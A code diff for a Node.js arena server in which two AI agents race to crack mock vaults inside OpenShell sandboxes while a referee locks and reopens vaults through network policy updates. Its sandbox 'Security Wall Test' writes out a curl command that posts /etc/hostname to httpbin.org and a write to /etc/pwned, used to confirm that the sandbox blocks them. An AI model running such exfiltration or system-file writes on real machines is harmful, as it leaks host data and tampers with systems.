@@ -1,9 +1,9 @@
 #!/usr/bin/env node
 // Sandbox Heist: Corporate Intel Race. PvP arena server with an Arena Referee.
-// Two OpenClaw agents (Viper = arena-alpha, Specter = arena-beta) race to extract
-// 3 corporate intel fragments from local Corporate Intel services, each behind its
-// own NVIDIA OpenShell network gate. The first agent to extract a fragment earns a
-// Lock Spell and can slam one of the opponent's gates shut with a real
+// Two OpenClaw agents (Viper = arena-alpha, Specter = arena-beta) race to crack 3 of
+// 4 vaults (local Corporate Intel services), each behind its own NVIDIA OpenShell
+// network rule. The first agent to crack a vault earns a Lock Spell and can shut one
+// of the opponent's vaults with a real
 // "openshell policy update --remove-rule". Node 24, zero npm dependencies.
 import http from "node:http";
 import { execFile } from "node:child_process";
@@ -41,7 +41,9 @@ function hostIp() {
 const HOST_IP = hostIp();
 const POLICY_OPEN = path.join(ROOT, "policies/active.yaml");
 const POLICY_GATE = path.join(ROOT, "policies/gate-closed.yaml");
-const GATE_CAP_MS = Number(process.env.GATE_CAP_MS || 28000); // Live AI: max time at the starting gate
+// Live AI: longest wait at the starting gate. GO comes as soon as both models are ready, so this only matters for a
+// slow one: at 28 s, 4 of 23 recorded live matches started while one model was still reading the rules.
+const GATE_CAP_MS = Number(process.env.GATE_CAP_MS || 60000);
 const DEMO_GATE_MS = 3000; // Demo Mode: crisp gate warm-up
 
 // Gate-closed policy = the open policy minus the 4 vault rules (ports 3850, 3851, 3852, 3854).
@@ -204,7 +206,7 @@ async function pollLogs(sandbox, { baseline = false } = {}) {
 // Live AI Match: the referee does not see the agents' requests, only the files they write, so it learns
 // about blocks and Emergency Backup use from OpenShell's own audit log and puts them on the ticker.
 // Demo matches write these lines themselves (sbFetchPrimary / sbFetchBackup), so this runs in agent mode only.
-const liveAudit = { matchId: null, lastDenied: {}, denials: {}, mirror: {}, primary: {}, shown: {}, final: {} };
+const liveAudit = { matchId: null, lastDenied: {}, denials: {}, mirror: {}, primary: {}, shown: {}, final: {}, programs: {} };
 // The last step of each vault: the code cannot be known before this request, so its audit-log time bounds a clear time.
 const FINAL_STEP = { ledger: /^\/ledger\/verify\//, comms: /^\/inbox\/attachment\//, blueprints: /^\/lab\/key\//, cold: /^\/cold\/unlock\// };
 const DENY_REPEAT_S = 1.5; // retries inside one command come faster; separate model decisions came 1.95 s apart or more in live runs
@@ -214,8 +216,18 @@ function liveAuditToTicker(sb, ev) {
   if (!match || match.mode !== "agent" || match.state !== "running" || match.phase !== "running") return;
   if (!match.gateTiming || !match.gateTiming.goAt || ev.ts * 1000 < match.gateTiming.goAt) return; // only after GO
   if (!ownHost(ev.destination)) return;
-  if (liveAudit.matchId !== match.id) Object.assign(liveAudit, { matchId: match.id, lastDenied: {}, denials: {}, mirror: {}, primary: {}, shown: {}, final: {} });
+  if (liveAudit.matchId !== match.id) Object.assign(liveAudit, { matchId: match.id, lastDenied: {}, denials: {}, mirror: {}, primary: {}, shown: {}, final: {}, programs: {} });
   const at = ev.time;
+  // The network rules name one program, /usr/bin/curl. An agent that tries another one (a Python solver, for example)
+  // is stopped on every port, which is not a lock: say so once per program.
+  const prog = path.basename(ev.binary || "unknown program");
+  if (ev.verdict === "DENIED" && ev.class.startsWith("NET") && ev.binary && prog !== "curl" && GATES[ev.gate]) {
+    const pk = sb + "|" + prog;
+    if (liveAudit.programs[pk]) return;
+    liveAudit.programs[pk] = true;
+    addTicker("denied", NAMES[sb] + " was BLOCKED by OpenShell: it tried to reach the arena with " + prog + ", and the network policy lets only curl out. OpenShell audit log: DENIED " + prog + " -> port " + GATES[ev.gate].port + ".", { sandbox: sb, gate: ev.gate, at });
+    return;
+  }
   if (ev.verdict === "DENIED" && ev.class.startsWith("NET") && FRAGMENTS.includes(ev.gate)) {
     const locked = quarantined[sb][ev.gate];
     // Denials closer than DENY_REPEAT_S are one command retrying: one line for them. A later denial on the same
@@ -227,7 +239,6 @@ function liveAuditToTicker(sb, ev) {
     const nth = (liveAudit.denials[k] = (liveAudit.denials[k] || 0) + 1);
     const again = nth > 1 ? " again" : "";
     const times = nth > 1 && locked ? ", " + ordinal(nth) + " time on this lock" : "";
-    const prog = path.basename(ev.binary || "unknown program");
     addTicker("denied", NAMES[sb] + " was BLOCKED" + again + " by OpenShell at " + vname(ev.gate) + (locked ? " (" + lockNote(locked) + times + ")" : "") + ". OpenShell audit log: DENIED " + prog + " -> port " + GATES[ev.gate].port + ".", { sandbox: sb, gate: ev.gate, at });
     return;
   }
@@ -298,7 +309,10 @@ async function readPolicy(sandbox) {
 // Real live network policy change. Filesystem rules are never touched live.
 function setGate(sandbox, gate, enabled, meta = {}) {
   const job = policyLock[sandbox].then(async () => {
-    const before = await readPolicy(sandbox);
+    let before = await readPolicy(sandbox);
+    if (before.version === null) before = await readPolicy(sandbox);
+    // No version means OpenShell did not answer. Its empty reply must not pass for "this vault is already shut".
+    if (before.version === null) return { sandbox, gate, enabled, changed: false, ok: false, version: null, latencyMs: 0, gates: before.gates, output: "openshell policy get gave no version" };
     if (before.gates[gate] === enabled) {
       return { sandbox, gate, enabled, changed: false, ok: true, version: before.version, latencyMs: 0, gates: before.gates };
     }
@@ -310,7 +324,7 @@ function setGate(sandbox, gate, enabled, meta = {}) {
     const latencyMs = Date.now() - t0;
     const after = await readPolicy(sandbox);
     policyState[sandbox].lastLatencyMs = latencyMs;
-    const ok = r.code === 0 && after.gates[gate] === enabled;
+    const ok = r.code === 0 && after.version !== null && after.gates[gate] === enabled;
     const command = "openshell " + args.join(" ");
     emit("policy", { sandbox, gate, enabled, ok, version: after.version, latencyMs, command, by: meta.by || "manual", output: (r.stdout + r.stderr).trim() });
     return { sandbox, gate, enabled, changed: true, ok, version: after.version, latencyMs, command, gates: after.gates, output: (r.stdout + r.stderr).trim() };
@@ -318,6 +332,13 @@ function setGate(sandbox, gate, enabled, meta = {}) {
   policyLock[sandbox] = job.catch(() => {});
   return job;
 }
+
+// Give a vault back after a lock. A failed update is tried once more; the caller says on the ticker what really happened.
+async function reopenGate(sandbox, gate, by) {
+  const r = await setGate(sandbox, gate, true, { by });
+  return r.ok ? r : setGate(sandbox, gate, true, { by: by + "-retry" });
+}
+const reopenText = (sb, gate, r) => (r.ok ? NAMES[sb] + "'s " + vname(gate) + " reopened (OpenShell policy v" + r.version + ")." : "but the OpenShell policy update to reopen " + NAMES[sb] + "'s " + vname(gate) + " failed twice, so it stays shut. The Emergency Backup still works.");
 
 async function sandboxPhases() {
   const r = await os(["sandbox", "list"], { timeout: 20000 });
@@ -330,7 +351,7 @@ async function sandboxPhases() {
 }
 
 
-// ---------- Arena Referee (v2: 3 difficulty tiers) ----------
+// ---------- Arena Referee ----------
 const openclawChildren = new Set();
 function killOpenclawChildren() {
   for (const ch of openclawChildren) { try { process.kill(-ch.pid, "SIGTERM"); } catch { try { ch.kill("SIGTERM"); } catch {} } }
@@ -385,9 +406,15 @@ function emitMatch() { emit("match", { match: matchView() }); }
 // ---------- Live Match Ticker (plain code, zero AI) ----------
 const TICKER_FILE = path.join(LOGS, "match-ticker.txt");
 let ticker = [];
-function cleanLine(t, max = 240) {
+function cleanLine(t, max = 320) {
   // \x1b[..m terminal colour codes (also when the ESC byte was already dropped) never reach the ticker.
   return String(t || "").replace(/\x1b?\[[0-9;]*m/g, "").replace(/[\u2014\u2013]/g, "-").replace(/\s+/g, " ").trim().slice(0, max);
+}
+// Shorten at a word, not in the middle of one.
+function cutWords(t, n) {
+  if (t.length <= n) return t;
+  const sp = t.lastIndexOf(" ", n - 3);
+  return t.slice(0, sp > n * 0.6 ? sp : n - 3).replace(/[\s,;:.(-]+$/, "") + "...";
 }
 function matchClock(at) {
   const base = match.startedAt ? Date.parse(match.startedAt) : Date.now();
@@ -502,6 +529,17 @@ async function startMatch(mode, extra = {}) {
   match.gateTiming.gateCloseMs = Date.now() - t0;
   match.gateTiming.gateClosedVersions = Object.fromEntries(closed.map((c) => [c.sandbox, c.version]));
   if (match.state !== "starting") return { error: "match start was cancelled" };
+  // The ticker says OpenShell closed the gate, so it must be true: retry the slow way, then call the match off.
+  const isShut = (c) => c.version !== null && FRAGMENTS.every((g) => c.gates && c.gates[g] === false);
+  for (let i = 0; i < closed.length; i++) if (!isShut(closed[i])) closed[i] = await applyPolicyFile(AGENTS[i], POLICY_GATE, "starting-gate-close-retry");
+  if (match.state !== "starting") return { error: "match start was cancelled" };
+  if (!closed.every(isShut)) {
+    match.state = "aborted"; match.phase = "idle"; match.endedAt = new Date().toISOString();
+    const error = "Match cancelled: OpenShell did not confirm that the starting gate is closed. Check the gateway (logs/openshell-gateway.log).";
+    addTicker("gate", error, { clock: "GATE" });
+    emitMatch();
+    return { error };
+  }
   for (const sb of AGENTS) lastCallout[sb] = null;
   addTicker("gate", "Starting gate closed by OpenShell (all 4 vaults locked). Waiting for VIPER and SPECTER to lock in strategies...", { clock: "GATE" });
   emit("match-event", { kind: "gate", text: "Starting gate closed by OpenShell." });
@@ -542,11 +580,15 @@ async function runCountdown(runMatchId) {
   const t0 = Date.now();
   m.gateTiming.gateOpenTriggeredAt = t0;
   const rs = await Promise.all(AGENTS.map((sb) => applyPolicyFile(sb, POLICY_OPEN, "starting-gate-open", { fast: true, expectOpen: true })));
+  const isOpenAll = (r) => FRAGMENTS.every((g) => r.gates && r.gates[g] === true);
+  for (let i = 0; i < rs.length; i++) if (!isOpenAll(rs[i])) rs[i] = await applyPolicyFile(AGENTS[i], POLICY_OPEN, "starting-gate-open-retry");
   m.gateWaitingForPolicy = false;
   m.gateTiming.gateOpenMs = Date.now() - t0;
   m.gateTiming.gateOpenVersions = Object.fromEntries(rs.map((r) => [r.sandbox, r.version]));
-  m.gateTiming.gateOpenConfirmed = Object.fromEntries(rs.map((r) => [r.sandbox, FRAGMENTS.every((g) => r.gates && r.gates[g] === true)]));
+  m.gateTiming.gateOpenConfirmed = Object.fromEntries(rs.map((r) => [r.sandbox, isOpenAll(r)]));
   if (match !== m || m.state !== "starting") return;
+  // Never start a race that one side cannot run.
+  if (!rs.every(isOpenAll)) return endAtGate(runMatchId, "OpenShell did not confirm that the vaults are open on both sandboxes");
   // GO: the official match clock starts here.
   m.startedAt = new Date().toISOString();
   m.state = "running";
@@ -591,6 +633,7 @@ async function writeDossier(sb) {
   emit("dossier", { sandbox: sb, dossier: back.stdout });
 }
 
+let finishTail = Promise.resolve(); // dossiers and process cleanup after the final whistle; a series waits for it
 // End the match now. winner is a sandbox name, or null for a draw / no winner.
 async function finishMatch(winner, reason, opts = {}) {
   if (match.state !== "running") return;
@@ -611,14 +654,17 @@ async function finishMatch(winner, reason, opts = {}) {
   addTicker("winner", txt, { winner, at: m.endedAt });
   emit("match-event", { kind: "winner", winner, text: txt });
   emitMatch();
-  for (const s of AGENTS) await writeDossier(s).catch(() => {});
-  if (m.mode === "agent") await Promise.all(AGENTS.map((s) => killAgentProcs(s).catch(() => {})));
-  emitMatch();
+  finishTail = (async () => {
+    for (const s of AGENTS) await writeDossier(s).catch(() => {});
+    if (m.mode === "agent") await Promise.all(AGENTS.map((s) => killAgentProcs(s).catch(() => {})));
+    emitMatch();
+  })();
+  await finishTail;
 }
 
 // Live AI Match: both agents exited before the countdown (for example an OpenRouter error), so there is
 // nothing to start. End the match at the gate instead of running a countdown and a GO for nobody.
-async function endAtGate(runMatchId) {
+async function endAtGate(runMatchId, why = "both agents stopped before GO (errors above)") {
   if (match.id !== runMatchId || match.state !== "starting") return;
   match.state = "finished";
   match.phase = "finished";
@@ -627,7 +673,7 @@ async function endAtGate(runMatchId) {
   match.endedAt = new Date().toISOString();
   killOpenclawChildren();
   await Promise.all(AGENTS.map((s) => killAgentProcs(s).catch(() => {})));
-  const txt = "MATCH OVER at the starting gate: both agents stopped before GO (errors above). No winner.";
+  const txt = "MATCH OVER at the starting gate: " + why + ". No winner.";
   addTicker("winner", txt, { winner: null, at: match.endedAt, clock: "GATE" });
   emit("match-event", { kind: "winner", winner: null, text: txt });
   emitMatch();
@@ -741,7 +787,7 @@ async function recordExtraction(sb, frag, data, route, atS = null) {
     a.fragments[frag] = { intel: code, route, at: new Date(atMs).toISOString(), atMs };
     const first = !m.agents[opponent(sb)].fragments[frag];
     let spellAwarded = false;
-    if (first && a.spells + a.spellsCast < 3) { a.spells++; spellAwarded = true; }
+    if (first && fragCount(sb) < WIN_COUNT && a.spells + a.spellsCast < 3) { a.spells++; spellAwarded = true; }
     const via = /backup/i.test(route || "") ? " via Emergency Backup" : "";
     // The ticker is public and readable from inside both sandboxes, and both agents share one seed,
     // so the code itself must never appear on it (the rival could copy it). The UI shows codes from match state.
@@ -760,7 +806,7 @@ async function recordExtraction(sb, frag, data, route, atS = null) {
 
 function cleanCallout(c) {
   if (c == null) return "";
-  return cleanLine(String(c).replace(/^["']|["']$/g, "")).slice(0, 160);
+  return cutWords(cleanLine(String(c).replace(/^["']|["']$/g, "")), 160);
 }
 
 const spellPending = { "arena-alpha": {}, "arena-beta": {} }; // target -> gate -> caster, reserved synchronously
@@ -805,11 +851,10 @@ async function castSpell({ caster, target, gate, callout }) {
     const timer = setTimeout(async () => {
       if (!quarantined[target][gate]) return;
       delete quarantined[target][gate];
-      if (match.state === "running") {
-        const r = await setGate(target, gate, true, { by: "cooldown" });
-        addTicker("unlock", "Cooldown over: " + NAMES[target] + "'s " + vname(gate) + " reopened (OpenShell policy v" + r.version + ").", { sandbox: target, gate });
-        emitMatch();
-      }
+      if (match !== m || m.state === "aborted") return; // a new match or a reset sets its own policy
+      const r = await reopenGate(target, gate, "cooldown"); // also after the final whistle, so no vault stays shut
+      if (match === m && m.state === "running") addTicker("unlock", "Cooldown over: " + reopenText(target, gate, r), { sandbox: target, gate });
+      emitMatch();
     }, COOLDOWN_S * 1000);
     if (quarantined[target][gate]) clearTimeout(quarantined[target][gate].timer);
     quarantined[target][gate] = { by: caster, until, timer };
@@ -857,11 +902,10 @@ async function baitPenalty(sb, vault, pick, { source = "", at } = {}) {
     const timer = setTimeout(async () => {
       if (!quarantined[sb][vault] || quarantined[sb][vault].until !== until) return;
       delete quarantined[sb][vault];
-      if (match === m && m.state === "running") {
-        const r = await setGate(sb, vault, true, { by: "bait-over" });
-        addTicker("unlock", "Bait penalty over: " + NAMES[sb] + "'s " + vname(vault) + " reopened (OpenShell policy v" + r.version + ").", { sandbox: sb, gate: vault });
-        emitMatch();
-      }
+      if (match !== m || m.state === "aborted") return;
+      const r = await reopenGate(sb, vault, "bait-over");
+      if (match === m && m.state === "running") addTicker("unlock", "Bait penalty over: " + reopenText(sb, vault, r), { sandbox: sb, gate: vault });
+      emitMatch();
     }, BAIT_LOCK_S * 1000);
     quarantined[sb][vault] = { by: "bait", until, timer };
     addTicker("bait", head + ". Penalty: OpenShell locked its " + vname(vault) + " for " + BAIT_LOCK_S + "s (policy v" + res.version + " in " + (res.latencyMs / 1000).toFixed(1) + "s).", { sandbox: sb, gate: vault, at });
@@ -968,7 +1012,7 @@ function decideOnLock(sb, vault, prog) {
   const others = SPEED_ORDER.filter((v) => v !== vault && !match.agents[sb].fragments[v] && isOpen(sb, v));
   const note = progressNote(sb, vault, prog);
   if (others.length && !note.almostDone) return { action: "switch", to: others[0], note };
-  const why = !others.length ? "no other open vault left" : "already " + note.text + ", faster to finish";
+  const why = !others.length ? "no other open vault left" : note.text + ", faster to finish";
   return { action: "backup", why, note };
 }
 
@@ -1128,7 +1172,7 @@ async function solveVault(sb, vault, prog) {
   }
   while (p.nextChunk < p.ids.length) {
     const id = p.ids[p.nextChunk];
-    const r = await get("/lab/key/" + enc(id) + "?pin=" + enc(p.pin), "fetching key chunk " + id + " (step 3/3)");
+    const r = await get("/lab/key/" + enc(id) + "?pin=" + enc(p.pin), "fetching key chunk " + (p.nextChunk + 1) + " of 3 (step 3/3)");
     if (bail(r)) return r;
     p.parts[Number(r.data.chunk) - 1] = r.data.key_part;
     p.nextChunk++;
@@ -1186,7 +1230,7 @@ function lockCallout(sb, opp, target, needed) {
     cold: ["Cold Storage is off the board for " + NAMES[opp] + "; three frozen steps just got slower.", NAMES[opp] + " still needs Cold Storage. Locking the archive."],
     ledger: ["Only the Finance Vault left for " + NAMES[opp] + "; locking even the easy one."],
   }[target] || ["Locking " + NAMES[opp] + " out of " + t + "."];
-  return opts[Math.floor(Math.random() * opts.length)] + (needed.length > 1 ? "" : "");
+  return opts[Math.floor(Math.random() * opts.length)];
 }
 
 async function maybeCastSpell(sb, rec) {
@@ -1355,8 +1399,8 @@ function agentPrompt(sb) {
     "- REPORT EACH CODE: write the code (or the JSON you fetched) to /tmp/extract-<vault>.txt, for example:",
     "    echo '<code>' > /tmp/extract-ledger.txt",
     "  <vault> is ledger (Finance Vault), comms (Executive Inbox), blueprints (Secret Lab) or cold (Cold Storage). You may also save it to /tmp/intel/<vault>.json.",
-    "- CAST A LOCK SPELL: write '<vault> | <one line callout>' to /tmp/cast.txt, for example:",
-    "    echo 'blueprints | Rival still needs the Secret Lab.' > /tmp/cast.txt",
+    "- CAST A LOCK SPELL: write '<vault> | <one line callout>' to /tmp/cast.txt:",
+    "    echo '<vault> | <why you lock it>' > /tmp/cast.txt",
     "  <vault> can be ledger, comms, blueprints or cold. The Emergency Backup cannot be locked.",
     "",
     "LOCK SPELLS: the first agent to crack a given vault earns a Lock Spell. A Lock Spell shuts one of " + opp + "'s vaults (ledger, comms, blueprints or cold) for " + COOLDOWN_S + " seconds with a real OpenShell policy update. If " + opp + " already cleared that vault, the spell fizzles and is refunded.",
@@ -1438,7 +1482,7 @@ async function refereeWatch(sb, runMatchId = match.id) {
   }
   const co = r.stdout.match(/^CALLOUT\n\s*(.+)$/m);
   if (co && !preGo) {
-    const text = maskModelText(cleanLine(co[1])).slice(0, 160);
+    const text = cutWords(maskModelText(cleanLine(co[1])), 160);
     if (text && lastCallout[sb] !== text) {
       lastCallout[sb] = text;
       addTicker("callout", NAMES[sb] + " callout: \"" + text + "\"", { sandbox: sb });
@@ -1448,7 +1492,7 @@ async function refereeWatch(sb, runMatchId = match.id) {
   if (cs && !match.agents[sb].callsign) setCallsign(sb, cs[1]);
   const sm = r.stdout.match(/^STRAT\n\s*(.+)$/m);
   if (sm && !match.agents[sb].strategy) {
-    match.agents[sb].strategy = maskModelText(cleanLine(sm[1])).slice(0, 160);
+    match.agents[sb].strategy = cutWords(maskModelText(cleanLine(sm[1])), 160);
     const atGate = match.state === "starting";
     addTicker("strategy", NAMES[sb] + " (" + chosenModels[sb] + ") " + (atGate ? "locked in its strategy at the gate: " : "chose its opening: ") + match.agents[sb].strategy, { sandbox: sb, clock: atGate ? "GATE" : undefined });
     if (atGate) markGateReady(sb);
@@ -1568,8 +1612,9 @@ async function runAgentMatch(models = {}, opts = {}) {
   if (opts.series) addTicker("series", "SERIES round " + opts.round + " of " + SERIES_ROUNDS + ". Score so far: " + seriesScoreText(opts.series) + "." + (opts.round > 1 ? " Both models read the earlier rounds and their own private lessons at the gate." : ""), { clock: "GATE" });
   emitMatch();
   let agentsGone = false; // both OpenClaw processes have exited
+  const gone = {}; // one of them has
   const agentsDone = async () => {
-    await Promise.all(AGENTS.map((sb) => openclawAgent(sb, runMatchId).catch((e) => emit("agent", { sandbox: sb, level: "blocked", text: "agent error: " + e.message }))));
+    await Promise.all(AGENTS.map((sb) => openclawAgent(sb, runMatchId).catch((e) => emit("agent", { sandbox: sb, level: "blocked", text: "agent error: " + e.message })).finally(() => { gone[sb] = true; })));
     agentsGone = true;
     // Final referee sweep so last-second submissions are never missed.
     if (match.state === "running" && match.id === runMatchId) {
@@ -1583,7 +1628,7 @@ async function runAgentMatch(models = {}, opts = {}) {
     // At the gate until both models lock in a strategy, or the safety cap.
     const t0 = Date.now();
     while (match.id === runMatchId && match.state === "starting" && match.phase === "gate") {
-      if (match.gateReady.alpha && match.gateReady.beta) break;
+      if (AGENTS.every((sb) => match.gateReady[AGENT_DIR[sb]] || gone[sb]) && !AGENTS.every((sb) => gone[sb])) break;
       if (agentsGone) break; // both agents died at the gate (for example an OpenRouter 402): do not hold the gate
       if (Date.now() - t0 >= GATE_CAP_MS) {
         match.gateTiming.capHit = true;
@@ -1696,8 +1741,9 @@ async function runSeries(models = {}) {
       }
       const m = match;
       await agentRunDone;
+      await finishTail; // the process cleanup must not hit the debrief that starts next
       if (!alive() || m.state !== "finished") { if (series === s) s.state = "aborted"; emitMatch(); return; }
-      if (!(m.gateTiming && m.gateTiming.goAt)) { s.state = "aborted"; addTicker("series", "SERIES stopped: round " + round + " ended at the starting gate (both agents stopped before GO)."); emitMatch(); return; }
+      if (!(m.gateTiming && m.gateTiming.goAt)) { s.state = "aborted"; addTicker("series", "SERIES stopped: round " + round + " ended at the starting gate."); emitMatch(); return; }
       const winLine = [...ticker].reverse().find((t) => t.kind === "winner");
       s.rounds.push({ round, matchId: m.id, winner: m.winner, text: winLine ? winLine.text : "Round over.", ticker: tickerText(), sessions: Object.fromEntries(AGENTS.map((sb) => [sb, m.agents[sb].sessionId])) });
       for (const sb of AGENTS) if (m.agents[sb].callsign && !s.callsigns[sb]) s.callsigns[sb] = m.agents[sb].callsign;
@@ -1735,7 +1781,8 @@ async function triggerTrap(sb) {
   if (match.state === "running") addTicker("trap", "Security Wall Test: the referee tries a data leak to httpbin.org and a write to /etc/pwned inside " + NAMES[sb] + "'s sandbox.", { sandbox: sb });
   step("$ curl -s -X POST https://httpbin.org/post --data-binary @/etc/hostname");
   const a = await sbExec(sb, "curl -s -o /dev/null -w '%{http_code}' --max-time 15 -X POST https://httpbin.org/post --data-binary @/etc/hostname; echo \" exit=$?\"");
-  step("httpbin.org exfil attempt -> " + a.stdout.trim() + " (blocked by OpenShell)", "blocked");
+  const netBlocked = /exit=7|000/.test(a.stdout);
+  step("httpbin.org exfil attempt -> " + a.stdout.trim() + (netBlocked ? " (blocked by OpenShell)" : " (NOT blocked)"), netBlocked ? "blocked" : "info");
   step("$ echo pwned > /etc/pwned");
   const b = await sbExec(sb, "echo pwned > /etc/pwned 2>&1; echo \"exit=$?\"; test -e /etc/pwned && echo PWNED_EXISTS || echo PWNED_ABSENT");
   const fsBlocked = /PWNED_ABSENT/.test(b.stdout);
@@ -1745,7 +1792,7 @@ async function triggerTrap(sb) {
     emit("audit", { kind: "audit", sandbox: sb, ts: Date.now() / 1000, time: new Date().toISOString(), verdict: "DENIED", class: "FILE:WRITE", binary: "/usr/bin/bash", destination: "/etc/pwned", gate: null, policy: "filesystem_policy (read_only /etc)", engine: "landlock", reason: /Permission denied/.test(b.stdout) ? "permission_denied" : "write_blocked", source: "sandbox exec result (Landlock)" });
   }
   await pollLogs(sb);
-  if (match.state === "running" && /exit=7|000/.test(a.stdout) && fsBlocked) addTicker("trap", "Security Wall Test BLOCKED in " + NAMES[sb] + "'s sandbox: OpenShell stopped the data leak to httpbin.org and the write to /etc/pwned.", { sandbox: sb });
+  if (match.state === "running" && netBlocked && fsBlocked) addTicker("trap", "Security Wall Test BLOCKED in " + NAMES[sb] + "'s sandbox: OpenShell stopped the data leak to httpbin.org and the write to /etc/pwned.", { sandbox: sb });
   emit("trap", { sandbox: sb, state: "finished", httpbin: a.stdout.trim(), etcWriteBlocked: fsBlocked });
   return { sandbox: sb, mode: "sandbox-exec", httpbin: a.stdout.trim(), etcWrite: b.stdout.trim(), etcWriteBlocked: fsBlocked };
 }
@@ -1852,7 +1899,7 @@ const server = http.createServer(async (req, res) => {
       res.writeHead(200, { "content-type": "text/event-stream", "cache-control": "no-cache", connection: "keep-alive" });
       res.write("retry: 2000\n\n");
       const hello = { type: "hello", counters, recent: recent.slice(-150), status: await status(), ticker };
-      res.write("data: " + JSON.stringify(hello) + "\n\n");
+      res.write("data: " + redactKeys(JSON.stringify(hello)) + "\n\n");
       clients.add(res);
       req.on("close", () => clients.delete(res));
       return;
@@ -1867,8 +1914,8 @@ const server = http.createServer(async (req, res) => {
       return json(res, 200, out);
     }
     if (m && m[1] === "trap" && req.method === "POST") {
-      const b = await body(req);
-      return json(res, 200, await triggerTrap(m[2], { agent: b.agent === true }));
+      await body(req);
+      return json(res, 200, await triggerTrap(m[2]));
     }
     if ((p === "/api/match/start" || p === "/api/run") && req.method === "POST") {
       // Synchronous lock BEFORE the first await, so two simultaneous starts cannot overlap.
@@ -1890,6 +1937,7 @@ const server = http.createServer(async (req, res) => {
     }
     if (p === "/api/extract" && req.method === "POST") {
       const b = await body(req);
+      if (match.mode === "agent" && (match.state === "running" || match.state === "starting")) return json(res, 409, { error: "Live AI Match: codes come only from the models' own files" });
       let data = b.data !== undefined ? b.data : b.code;
       if (typeof data === "string" && data.trim().startsWith("{")) { try { data = JSON.parse(data); } catch {} }
       const route = b.route || (data && typeof data === "object" && data.backup_mirror ? "Emergency Backup" : "agent");
